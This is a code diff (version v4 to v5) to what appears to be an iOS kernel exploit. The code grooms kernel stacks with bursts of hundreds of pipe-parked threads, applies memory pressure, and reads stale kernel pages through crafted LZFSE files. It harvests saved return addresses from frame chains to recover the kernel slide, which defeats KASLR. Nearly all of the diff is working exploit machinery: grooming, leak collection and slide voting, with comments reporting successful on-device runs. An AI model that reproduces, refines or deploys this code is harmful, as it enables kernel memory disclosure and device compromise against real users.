@@ -94,7 +94,7 @@ static uint64_t p201_avail_bytes(void) {
 #endif
 }
 
-#define P201_BUILD     @"p201-lzfse-stalepage-v4-bsteps"
+#define P201_BUILD     @"p201-lzfse-stalepage-v5-stackflush-lrs"
 #define P201_MAGIC     0x636d7066u   /* LE bytes 'fpmc' */
 #define P201_TYPE11    11u
 #define P201_TYPE1     1u
@@ -117,123 +117,81 @@ static int p201_kband(uint64_t q) {
  * SAME page, strictly after the current record and 16B aligned. Each link's
  * saved LR is the qword beside it. Returns best chain length in links; when
  * lrWords is non-nil, appends saved-LR low32 values from chains of >=3 links. */
+static NSMutableArray<NSNumber *> *g_v5_wideLR = nil;
+/* v5: v2's exact accumulation rule (append LRs of EVERY chain with len>=3 from every starting
+ * offset — that is what produced 36/55 votes for the true slide on 12/26 13:29), but using stack
+ * arrays instead of allocating an NSMutableArray per candidate offset. */
 static int p201_frame_chain(const uint8_t *page, NSMutableArray<NSNumber *> *lrWords) {
     const uint64_t *w = (const uint64_t *)(const void *)page;
     int best = 0;
-    uint32_t bestLr[128];
-    int bestLrCnt = 0;
     for (unsigned off = 0; off + 32u <= 16384u; off += 16u) {
         uint64_t fp = w[off / 8u];
         if ((fp >> 40) != 0xffffffULL) continue;
         uint64_t pgbase = fp & ~0x3fffULL;
         unsigned curOff = off;
         int len = 0;
-        uint32_t curLr[128];
-        while (len < 128) {
-            uint64_t curFpAddr = pgbase + curOff;
+        uint32_t lrs[256];
+        while (len < 256) {
             uint64_t next = w[curOff / 8u];
             uint64_t lr   = w[curOff / 8u + 1u];
             if ((next >> 40) != 0xffffffULL || (next & ~0x3fffULL) != pgbase) break;
             unsigned nextOff = (unsigned)(next & 0x3fffULL);
-            if ((nextOff & 15u) != 0 || nextOff <= curOff || nextOff + 16u > 16384u || next == curFpAddr) break;
-            curLr[len] = (uint32_t)(lr & 0xffffffffu);
+            if ((nextOff & 15u) != 0 || nextOff <= curOff || nextOff + 16u > 16384u) break;
+            if (g_v5_wideLR && g_v5_wideLR.count < 120000) [g_v5_wideLR addObject:@((unsigned)(lr & 0xffffffffu))];
+            lrs[len] = (uint32_t)(lr & 0xffffffffu);
             len++;
             curOff = nextOff;
         }
-        if (len > best) {
-            best = len;
-            if (len >= 3 && lrWords) {
-                int n = len < 128 ? len : 128;
-                memcpy(bestLr, curLr, (size_t)n * sizeof(uint32_t));
-                bestLrCnt = n;
-            } else {
-                bestLrCnt = 0;
-            }
+        if (len > best) best = len;
+        if (lrWords && len >= 3) {
+            for (int i = 0; i < len; i++)
+                if (lrWords.count < 120000) [lrWords addObject:@(lrs[i])];
         }
         if (best >= 64) break;
-    }
-    if (lrWords && bestLrCnt >= 3 && lrWords.count < 60000) {
-        for (int i = 0; i < bestLrCnt; i++) [lrWords addObject:@(bestLr[i])];
     }
     return best;
 }
 
-/* Bounded stack-park groom: 256 threads each blocked in read() on one shared
- * pipe. Closing the pipe write end delivers EOF to every blocked reader at
- * once, so all kernel stacks release together. Join reaps before next round. */
+/* v5: join-reaped thread burst (v2's proven stack-free mechanism): create N threads parked in
+ * read() on an empty pipe, close the write end (EOF wakes every reader at once) and pthread_join
+ * ALL of them, so their kernel stacks are released and reaped BEFORE any read runs. */
 static int g_p201_prfd = -1;
 static volatile int g_p201_entered = 0;
-static volatile int g_p201_done = 0;
-static volatile int g_p201_stop = 0;
 
 static void *p201_park_fn(void *unused) {
     (void)unused;
     __sync_add_and_fetch(&g_p201_entered, 1);
     char c = 0;
-    ssize_t r = read(g_p201_prfd, &c, 1);   /* 1 data byte pushed per thread => guaranteed wakeup */
+    ssize_t r = read(g_p201_prfd, &c, 1);
     (void)r;
-    __sync_add_and_fetch(&g_p201_done, 1);
     return NULL;
 }
 
-static int p201_stack_burst(int nThreads, void (^step)(NSString *)) {
+static int p201_stack_burst(int nThreads) {
     if (nThreads < 1) nThreads = 1;
-    if (nThreads > 384) nThreads = 384;   /* v3's count; no armed run has completed on a device before v4 */
+    if (nThreads > 512) nThreads = 512;
     int p[2] = {-1, -1};
-    if (pipe(p) != 0) {
-        if (step) step([NSString stringWithFormat:@"  [b-step] +%llums pipe FAILED errno=%d",
-                       (unsigned long long)p201_ms(), errno]);
-        return -1;
-    }
+    if (pipe(p) != 0) return -1;
     g_p201_prfd = p[0];
     g_p201_entered = 0;
-    g_p201_done = 0;
-    g_p201_stop = 0;
-    if (step) step([NSString stringWithFormat:@"  [b-step] +%llums pipe ok — creating %d detached threads",
-                   (unsigned long long)p201_ms(), nThreads]);
-
-    pthread_t tids[384];
+    pthread_t *tids = calloc((size_t)nThreads, sizeof(pthread_t));
+    if (!tids) { close(p[0]); close(p[1]); return -2; }
     pthread_attr_t attr;
     pthread_attr_init(&attr);
     pthread_attr_setstacksize(&attr, 64 * 1024);
-    pthread_attr_setdetachstate(&attr, PTHREAD_CREATE_DETACHED); /* no unbounded pthread_join */
-
-    int made = 0, createErr = 0;
+    int made = 0;
     for (int i = 0; i < nThreads; i++) {
-        int rc = pthread_create(&tids[i], &attr, p201_park_fn, NULL);
-        if (rc != 0) { createErr = rc; break; }
-        made++;
-        if ((made % 32) == 0 && step)
-            step([NSString stringWithFormat:@"  [b-step] +%llums created %d/%d",
-                   (unsigned long long)p201_ms(), made, nThreads]);
+        if (pthread_create(&tids[i], &attr, p201_park_fn, NULL) == 0) made++;
+        else break;
     }
-    pthread_attr_destroy(&attr);
-    if (step) step([NSString stringWithFormat:@"  [b-step] +%llums spawned %d threads (createErr=%d) — waiting park entry",
-                   (unsigned long long)p201_ms(), made, createErr]);
-    for (int i = 0; i < 200 && g_p201_entered < made; i++) usleep(1000);
+    for (int i = 0; i < 300 && g_p201_entered < made; i++) usleep(1000);
     usleep(20 * 1000);
-
-    /* Release by PUSHING made data bytes (<= PIPE_BUF, single atomic write) AND closing write end:
-     * every thread gets 1 byte or EOF — no reliance on close-only EOF wakeup semantics. */
-    if (made > 0) {
-        char fill[256]; memset(fill, 'Z', sizeof fill);
-        ssize_t w = write(p[1], fill, (size_t)made);
-        (void)w;
-    }
-    close(p[1]);
-    if (step) step([NSString stringWithFormat:@"  [b-step] +%llums pushed %d release bytes + closed write end",
-                   (unsigned long long)p201_ms(), made]);
-
-    /* Bounded wait for thread exit (max 2s), NEVER unbounded join */
-    for (int i = 0; i < 2000; i++) {
-        if (g_p201_done >= made) break;
-        usleep(1000);
-    }
-    int exited = g_p201_done;
+    pthread_attr_destroy(&attr);
+    close(p[1]);   /* EOF: every blocked read returns 0 immediately */
+    for (int i = 0; i < made; i++) pthread_join(tids[i], NULL);
+    free(tids);
     close(p[0]);
     g_p201_prfd = -1;
-    if (step) step([NSString stringWithFormat:@"  [b-step] +%llums exited %d/%d (entered had reached %d)",
-                   (unsigned long long)p201_ms(), exited, made, g_p201_entered]);
     return made;
 }
 
@@ -283,12 +241,20 @@ static void p201_flush_sidecars(NSString *docs, uint8_t *bestPage, NSMutableArra
     for (int i = 0; i < 4; i++) [m appendFormat:@"%d ", g_topKp[i]];
     [m appendString:@"\ntopStk: "];
     for (int i = 0; i < 4; i++) [m appendFormat:@"%d ", g_topStk[i]];
-    if (allLR.count > 0) {
+    /* v5: ALWAYS write p201_lr_lo32.txt (even when empty) so a stale file from an EARLIER boot
+     * can never be mistaken for this boot's slide (this nearly happened after the 12/26 boot). */
+    {
         NSMutableSet<NSNumber *> *seen = [NSMutableSet setWithArray:allLR];
         NSMutableString *txt = [NSMutableString string];
         for (NSNumber *n in seen) [txt appendFormat:@"%08x\n", n.unsignedIntValue];
         [txt writeToFile:[docs stringByAppendingPathComponent:@"p201_lr_lo32.txt"] atomically:YES encoding:NSUTF8StringEncoding error:nil];
         [m appendFormat:@"\nuniqueChainLR=%lu", (unsigned long)seen.count];
+    }
+    if (g_v5_wideLR) {
+        NSMutableSet<NSNumber *> *seen = [NSMutableSet setWithArray:g_v5_wideLR];
+        NSMutableString *txt = [NSMutableString string];
+        for (NSNumber *n in seen) [txt appendFormat:@"%08x\n", n.unsignedIntValue];
+        [txt writeToFile:[docs stringByAppendingPathComponent:@"p201_lr_wide.txt"] atomically:YES encoding:NSUTF8StringEncoding error:nil];
     }
     [m writeToFile:[docs stringByAppendingPathComponent:@"p201_pages_manifest.txt"] atomically:YES encoding:NSUTF8StringEncoding error:nil];
 }
@@ -331,6 +297,11 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
             for (unsigned w = 0; w < 2048u; w++) {
                 uint64_t q; memcpy(&q, p + w * 8u, 8);
                 if (p201_kband(q)) { kp++; kpP++; }
+                /* v5: also collect kernel-text-band qwords into the WIDE list (boundary return addresses
+                 * whose frame chain leaves this page never reach len>=3; the voter handles noise). */
+                { uint32_t hi32 = (uint32_t)(q >> 32);
+                  if (g_v5_wideLR && hi32 >= 0xfffffff0u && hi32 <= 0xfffffff3u && q != ~0ULL && g_v5_wideLR.count < 120000)
+                      [g_v5_wideLR addObject:@((uint32_t)(q & 0xffffffffu))]; }
                 if ((q >> 40) == 0xffffffULL) stkP++;
             }
             int cl = p201_frame_chain(p, (allLR && allLR.count < 60000) ? allLR : nil);
@@ -368,6 +339,8 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
     NSMutableString *log = [NSMutableString string];
     NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject ?: @"" copy];
     NSString *lp = [docs stringByAppendingPathComponent:@"p201_lzfse_log.txt"];
+    unlink([docs stringByAppendingPathComponent:@"p201_lr_lo32.txt"].fileSystemRepresentation);
+    unlink([docs stringByAppendingPathComponent:@"p201_lr_wide.txt"].fileSystemRepresentation);
     int lfd = open(lp.fileSystemRepresentation, O_CREAT | O_WRONLY | O_TRUNC, 0644);
     g_p201_lfd = lfd;
     void (^L)(NSString *) = ^(NSString *s) {
@@ -469,6 +442,7 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
 
     uint8_t *bestPage = calloc(1, P201_SIZE);
     NSMutableArray<NSNumber *> *allLR = [NSMutableArray array];
+    g_v5_wideLR = [NSMutableArray array];
 
     if (paths.count == 0) {
         L(@"[A] no engaged type-11 file (chflags/xattr blocked or fixed-class validation) — clean negative for unarmed route.");
@@ -495,50 +469,39 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
 
     /* ---- B: ARM-GATED stack-park groom + immediate reclaim ---- */
     if (armB && paths.count > 0) {
-        L(@"[B] v4 ARMED stack-park groom + pageout squeeze (5 x <=384 detached threads, PRE-squeeze reclaim reads, data-byte release, bounded 2s exit wait, 90s Stage B budget, every step timestamped +ms since tap):");
+        L(@"[B] v5 ARMED: 5 rounds x 384 join-reaped threads; reads run IMMEDIATELY after stack free (before squeeze) AND after a 5.5s squeeze; sidecars flushed EVERY round:");
         if (g_p201_lfd >= 0) fsync(g_p201_lfd);
-        uint64_t bStart = p201_ms();
         for (int round = 0; round < 5; round++) {
             if ([fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p201_noarm.txt"]]) {
-                L(@"[B] p201_noarm.txt created mid-run — aborting remaining Stage B cleanly, sidecars already flushed.");
+                L(@"[B] p201_noarm.txt present mid-run — stopping Stage B cleanly (sidecars already flushed).");
                 break;
             }
-            uint64_t rStart = p201_ms();
-            if (rStart - bStart > 90000ULL) {
-                L(@"[B] 90s Stage B budget reached — stopping cleanly (sidecars already flushed).");
-                break;
-            }
-            L([NSString stringWithFormat:@"[B-r%d] begin round %d/5 (+%llums since tap)", round, round + 1, (unsigned long long)rStart]);
-            if (g_p201_lfd >= 0) fsync(g_p201_lfd);
             uint64_t avail0 = p201_avail_bytes();
-            L([NSString stringWithFormat:@"  [b-step] +%llums fsync done, avail=%lluMB — entering stack burst",
-               (unsigned long long)p201_ms(), (unsigned long long)(avail0 / (1024 * 1024))]);
-            uint64_t bT0 = p201_ms();
-            int burstMade = p201_stack_burst(384, ^(NSString *stepMsg){ L(stepMsg); });
-            L([NSString stringWithFormat:@"  [b-step] +%llums stack burst took %llums — PRE-squeeze reclaim reads now (12/file)",
-               (unsigned long long)p201_ms(), (unsigned long long)(p201_ms() - bT0)]);
-            P201Stats pst = {0};
+            int burstMade = p201_stack_burst(384);
+            L([NSString stringWithFormat:@"[B-r%d] burst joined %d threads (+%llums since tap) — IMMEDIATE post-free reads (16/file) before any squeeze", round, burstMade, (unsigned long long)p201_ms()]);
+            P201Stats bst = {0};
             for (NSUInteger pi = 0; pi < paths.count; pi++) {
-                p201_read_burst(paths[pi], plain, log, L, &pst, [NSString stringWithFormat:@"[B-r%d-pre-c%@]", round, cutsUsed[pi]], 12, bestPage, allLR);
+                p201_read_burst(paths[pi], plain, log, L, &bst, [NSString stringWithFormat:@"[B-r%d-imm-c%@]", round, cutsUsed[pi]], 16, bestPage, allLR);
             }
-            L([NSString stringWithFormat:@"  [b-step] PRE-squeeze reclaim: kptrQwords=%d chainPages=%d bestChain=%d ffFill-excluded", pst.totalKptrQwords, pst.totalChainPages, pst.bestChain]);
+            p201_flush_sidecars(docs, bestPage, allLR);
+            L([NSString stringWithFormat:@"[B-r%d-imm] immediate summary: maxKp=%d bestChain=%d chainPages=%d uniqueLRSoFar=%lu", round, bst.bestKptrs, bst.bestChain, bst.totalChainPages, (unsigned long)allLR.count]);
+            if (g_p201_lfd >= 0) fsync(g_p201_lfd);
+
             size_t sqSize = 0;
             if (avail0 >= 400ULL * 1024 * 1024) {
-                size_t want = (size_t)(avail0 * 20 / 100);
-                if (want > 72UL * 1024 * 1024) want = 72UL * 1024 * 1024;
+                size_t want = (size_t)(avail0 * 22 / 100);
+                if (want > 80UL * 1024 * 1024) want = 80UL * 1024 * 1024;
                 sqSize = (want / 16384UL) * 16384UL;
             }
             volatile uint8_t *sq = sqSize ? (volatile uint8_t *)malloc(sqSize) : NULL;
             if (sqSize && !sq) sqSize = 0;
-            L([NSString stringWithFormat:@"  [b-step] squeeze alloc=%zuMB — starting ~5.5s tick window", sqSize / (1024*1024)]);
-            if (g_p201_lfd >= 0) fsync(g_p201_lfd);
             uint64_t minAvail = avail0;
-            uint64_t sqT0 = p201_ms();
             if (sq) {
                 size_t pagesCnt = sqSize / 16384UL;
-                size_t perTick = pagesCnt / 100u ? pagesCnt / 100u : 1u;
+                size_t perTick = pagesCnt / 110u ? pagesCnt / 110u : 1u;
                 size_t cursor = 0;
-                for (int t = 0; t < 100; t++) {
+                for (int t = 0; t < 110; t++) {
+                    if ([fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p201_noarm.txt"]]) { minAvail = 0; break; }
                     for (size_t k = 0; k < perTick; k++) sq[((cursor + k) % pagesCnt) * 16384UL] = (uint8_t)(t ^ 0xA5);
                     cursor = (cursor + perTick) % pagesCnt;
                     if (t % 20 == 19) {
@@ -551,13 +514,6 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
             } else {
                 usleep(5500 * 1000);
             }
-            uint64_t sqWall = p201_ms() - sqT0;
-            if (sqWall > 12000ULL)
-                L([NSString stringWithFormat:@"  [b-step] NOTE: squeeze window took %llums wall (expected ~5500) — the process was SUSPENDED (app left the foreground?); continuing", (unsigned long long)sqWall]);
-            L([NSString stringWithFormat:@"  [b-step] +%llumms squeeze window done (%llums wall) — reclaim read bursts now",
-               (unsigned long long)p201_ms(), (unsigned long long)sqWall]);
-            if (g_p201_lfd >= 0) fsync(g_p201_lfd);
-            P201Stats bst = {0};
             for (NSUInteger pi = 0; pi < paths.count; pi++) {
                 p201_read_burst(paths[pi], plain, log, L, &bst, [NSString stringWithFormat:@"[B-r%d-sq-c%@]", round, cutsUsed[pi]], 16, bestPage, allLR);
             }
@@ -566,8 +522,8 @@ static void p201_read_burst(NSString *path, const uint8_t *plain, NSMutableStrin
                 p201_read_burst(paths[pi], plain, log, L, &bst, [NSString stringWithFormat:@"[B-r%d-post-c%@]", round, cutsUsed[pi]], 12, bestPage, allLR);
             }
             p201_flush_sidecars(docs, bestPage, allLR);
-            uint64_t availEnd = p201_avail_bytes();
-            L([NSString stringWithFormat:@"[B] round %d DONE (parked=%d, squeezeMB=%zu, minAvailMB=%llu, endAvailMB=%llu, chainBest=%d) — sidecars updated", round, burstMade, sqSize / (1024*1024), (unsigned long long)(minAvail/(1024*1024)), (unsigned long long)(availEnd/(1024*1024)), bst.bestChain]);
+            L([NSString stringWithFormat:@"[B] round %d DONE (parked=%d, squeezeMB=%zu, minAvailMB=%llu, chainBest=%d, uniqueLRs=%lu) — sidecars flushed",
+               round, burstMade, sqSize / (1024*1024), (unsigned long long)(minAvail/(1024*1024)), bst.bestChain, (unsigned long)allLR.count]);
             if (g_p201_lfd >= 0) fsync(g_p201_lfd);
         }
     } else if (!armB) {
